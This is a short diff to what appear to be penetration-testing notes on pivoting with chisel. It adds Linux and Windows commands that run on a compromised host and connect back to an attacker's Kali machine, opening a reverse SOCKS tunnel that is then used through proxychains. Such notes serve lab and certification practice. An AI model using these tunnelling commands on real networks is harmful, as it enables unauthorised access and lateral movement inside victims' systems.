@@ -75,7 +75,12 @@ kali@kali:~$ chisel server --port 8080 --reverse
 
 //in host_b,compromised; connect server and output all into the server port
 
+for linux:
 chisel client kali_IP:8080 R:socks > /dev/null 2<&1 &
+
+for Win
+.\chisel.exe client kali_IP:8080 R:socks
+
 
 //use ncat to force traffic, and the proxy will go port 1080 not 8080, if you use 'ss', you will see it listening
 //change etc/proxychain.conf to 1080
